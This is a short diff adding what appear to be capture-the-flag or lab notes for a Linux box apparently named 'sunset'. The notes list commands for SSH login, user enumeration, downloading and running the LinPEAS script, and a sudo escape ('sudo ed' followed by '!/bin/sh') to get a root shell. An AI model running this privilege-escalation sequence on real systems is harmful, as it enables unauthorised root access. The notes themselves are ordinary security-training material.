@@ -1,0 +1,20 @@
+ssh sunset@192.168.1.10
+
+whoami
+id
+
+wget linpeas repo link
+
+chmod +x linpeas.sh
+
+./linpeas.sh
+
+sudo -l
+
+sudo ed
+
+!/bin/sh
+
+whoami
+id
+hostname
